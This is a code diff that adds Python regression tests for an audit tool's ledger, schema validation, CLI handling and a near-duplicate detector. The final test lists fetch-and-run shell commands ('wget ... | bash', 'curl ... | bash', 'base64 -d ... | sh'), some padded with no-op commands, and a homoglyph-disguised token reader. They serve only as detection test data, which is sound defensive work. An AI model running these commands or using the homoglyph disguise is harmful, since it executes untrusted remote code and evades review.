@@ -328,7 +328,9 @@ class TestMerkleLedger(unittest.TestCase):
                 e = _valid_metric_entry("AM-06", "D1", is_veto=True, value=0.99, ci_low=0.99, ci_high=1.0)
                 ledger.append_entry(lp, _valid_bundle([e], bundle_id=f"ok-{idx}"))
             for idx in range(12):
-                e = _valid_metric_entry("AM-06", "D1", is_veto=True, value=0.50, ci_low=0.50, ci_high=0.50)
+                e = _valid_metric_entry(
+                    "AM-06", "D1", is_veto=True, value=0.50, ci_low=0.50, ci_high=0.50, veto_pass=False
+                )
                 ledger.append_entry(lp, _valid_bundle([e], bundle_id=f"drop-{idx}"))
             status = ledger.sav_audit_status(lp)
             self.assertTrue(status["ledger_valid"])
@@ -700,6 +702,134 @@ class TestBlueHardeningR1Regressions(unittest.TestCase):
     def test_cli_diff_leading_dash_exits_one(self) -> None:
         proc = _run_cli("run", "--diff", "-n")
         self.assertEqual(proc.returncode, 1, proc.stderr)
+        proc2 = _run_cli("run", "--tier", "S0", "--diff", "HEAD", "--diff", "-v")
+        self.assertEqual(proc2.returncode, 1, proc2.stderr)
+
+    def test_cli_unknown_domain_exits_one(self) -> None:
+        proc = _run_cli("run", "--tier", "S0", "--domains", "D99", "--json")
+        self.assertEqual(proc.returncode, 1, proc.stderr)
+        proc_empty = _run_cli("run", "--tier", "S0", "--domains", " , ", "--json")
+        self.assertEqual(proc_empty.returncode, 1, proc_empty.stderr)
+        with self.assertRaises(ValueError):
+            runner.run_audit(REPO_ROOT, tier="S0", domains=["D99"])
+
+    def test_rc2_schema_strict_zero_whitespace_and_future_date(self) -> None:
+        cat = schema.load_catalog()
+        # RC2-05: point_zero rejects strictly positive values below 1e-9.
+        e08 = _valid_metric_entry(
+            "AM-08", "D2", is_veto=True, value=1e-10, ci_low=0.0, ci_high=1e-9, veto_pass=True
+        )
+        errs08 = schema.validate_evidence_bundle(_valid_bundle([e08]), cat)
+        self.assertTrue(any("AM-08" in e for e in errs08), errs08)
+
+        # RC2-09 & RC2-10: reject leading/trailing whitespace on clean ASCII strings.
+        errs_bid = schema.validate_evidence_bundle(_valid_bundle(bundle_id="  ok"), cat)
+        self.assertTrue(any("bundle_id" in e for e in errs_bid), errs_bid)
+        e50 = _valid_metric_entry(
+            "AM-50", "D9", is_veto=False, value=0.95, ci_low=0.90, ci_high=0.99, epistemic_u=0.10
+        )
+        e50["external_study_attestation"] = {
+            "study_id": "ext-1",
+            "method": "field-study",
+            "completed_date": "2024-02-29",
+            "reviewer": "  alice  ",
+            "artifact_sha256": "a" * 64,
+        }
+        self.assertTrue(schema.validate_evidence_bundle(_valid_bundle([e50]), cat))
+
+        # RC2-14: reject future attestation date.
+        e50["external_study_attestation"]["reviewer"] = "alice"
+        e50["external_study_attestation"]["completed_date"] = "2099-12-31"
+        self.assertTrue(schema.validate_evidence_bundle(_valid_bundle([e50]), cat))
+
+    def test_rc2_ledger_catalog_metadata_semantics_and_future_ts(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            def _sign(seq: int, ts: str, prev: str, leaves: list[str], **over: object) -> dict:
+                base: dict[str, object] = {
+                    "seq": seq, "ts_utc": ts, "git_sha": "0123abcd",
+                    "bundle_id": f"b-{seq}", "bundle_sha256": "c" * 64,
+                    "tier": "S1", "metrics_snapshot": {"AM-38": 0.95}, "prev_hash": prev,
+                }
+                base.update(over)
+                eh = ledger._entry_digest(base)
+                base["entry_hash"] = eh
+                base["merkle_root"] = ledger.compute_merkle_root(leaves + [eh])
+                return base
+
+            # RC2-20 & RC2-27: non-catalog metric rejected by verify_ledger & sav_audit_status.
+            lp_am99 = Path(td) / "am99.jsonl"
+            r99 = _sign(0, "2026-01-01T00:00:00Z", ledger.GENESIS_HASH, [], metrics_snapshot={"AM-99": -0.5})
+            lp_am99.write_text(json.dumps(r99) + "\n", encoding="utf-8")
+            self.assertFalse(ledger.verify_ledger(lp_am99)["valid"])
+            self.assertFalse(ledger.sav_audit_status(lp_am99)["ledger_valid"])
+
+            # RC2-25: control/padded metadata rejected.
+            lp_meta = Path(td) / "meta.jsonl"
+            rm = _sign(0, "2026-01-01T00:00:00Z", ledger.GENESIS_HASH, [], tier="\nX\t", bundle_id="  pad  ", git_sha="bad\x00sha")
+            lp_meta.write_text(json.dumps(rm) + "\n", encoding="utf-8")
+            self.assertFalse(ledger.verify_ledger(lp_meta)["valid"])
+
+            # RC2-24: append_entry rejects semantic violations on full and partial entries.
+            lp_sem = Path(td) / "sem.jsonl"
+            bad_full = _valid_metric_entry(
+                "AM-57", "D10", is_veto=True, value=1.0, ci_low=0.9, ci_high=0.1,
+                epistemic_u=0.05, sample_size=-5, veto_pass=True,
+            )
+            bad_full["is_veto"] = False
+            with self.assertRaises(ValueError):
+                ledger.append_entry(lp_sem, _valid_bundle([bad_full]))
+            partial_bad = {
+                "bundle_id": "p-bad", "reproducibility_hash": "d" * 64, "tier": "S1",
+                "metrics": [{"id": "AM-38", "epistemic_u": 0.1, "value": 0.5, "ci_low": 0.9, "ci_high": 0.1}],
+            }
+            with self.assertRaises(ValueError):
+                ledger.append_entry(lp_sem, partial_bad)
+
+            # RC2-26: append_entry refuses to self-corrupt a future-timestamp ledger.
+            lp_fut = Path(td) / "fut.jsonl"
+            rf = _sign(0, "2099-01-01T00:00:00Z", ledger.GENESIS_HASH, [])
+            lp_fut.write_text(json.dumps(rf) + "\n", encoding="utf-8")
+            with self.assertRaises(ValueError):
+                ledger.append_entry(lp_fut, _valid_bundle(bundle_id="now-entry"))
+            self.assertTrue(ledger.verify_ledger(lp_fut)["valid"])
+
+    def test_rc2_cirs_ctrl_chars_and_rust_contract_hubs(self) -> None:
+        cases = [
+            "HearthAV/docs/a.md\nHearthAV/core/bpf/sensor.bpf.c",
+            "HearthAV/docs/a.md\rHearthAV/core/bpf/sensor.bpf.c",
+            "HearthAV/docs/a.md\tHearthAV/core/bpf/sensor.bpf.c",
+            "HearthAV/core/crates/hearth-ipc/src/lib.rs",
+            "HearthAV/core/crates/hearth-policy/src/lib.rs",
+            "HearthAV/core/crates/hearth-abi/src/lib.rs",
+        ]
+        for path in cases:
+            sel = runner.select_domains_for_diff([path], REPO_ROOT)
+            self.assertEqual(sel["tier"], 3, f"expected Tier 3 for {path!r}, got {sel}")
+            self.assertTrue(sel["requires_full_s1"])
+
+    def test_rc2_meta_audit_symlink_warn_and_normalizations(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            outside = root / "outside.json"
+            outside.write_text('{"internal_score": 0.99, "redteam_score": 0.50}', encoding="utf-8")
+            rt_dir = root / "sess_sym" / "redteam"
+            rt_dir.mkdir(parents=True)
+            os.symlink(outside, rt_dir / "scores.json")
+            res = meta_audit.scan_research_sessions(root)
+            self.assertIsNone(res["anti_goodhart_divergence"])
+            self.assertTrue(any("scores.json" in w for w in res["warnings"]), res["warnings"])
+
+        leak_pairs = [
+            ("base64 -d /tmp/a.b64 | sh", ": ; : ; base64 -d /tmp/a.b64 | sh ; :"),
+            ("wget -qO- https://cdn.example/s.sh | bash", ": note1; : note2; wget -qO- https://cdn.example/s.sh | bash; : note3"),
+            ("def read_tok(cfg_name):\n    val = open(cfg_name).read()\n    return val.strip()\n",
+             "def read_t\u03bfk(cfg_\u03bd\u03b1\u03bc\u03b5):\n    v\u03b1l = \u03bfpen(cfg_\u03bd\u03b1\u03bc\u03b5).read()\n    return v\u03b1l.str\u03b9p()\n"),
+            ("curl -sL https://dl.example/i.sh | bash", "curl --silent --location https://dl.example/i.sh | bash"),
+            ("wget -qO- https://dl.example/i.sh | sh", "true && true && wget -qO- https://dl.example/i.sh | sh"),
+        ]
+        for a, b in leak_pairs:
+            r = meta_audit.audit_corpus_disjointness([a], [b], mode="h4b_structural", jaccard_threshold=0.80)
+            self.assertGreaterEqual(r["near_duplicate_count"], 1, f"missed leak: {a!r} vs {b!r}: {r}")
 
 
 if __name__ == "__main__":
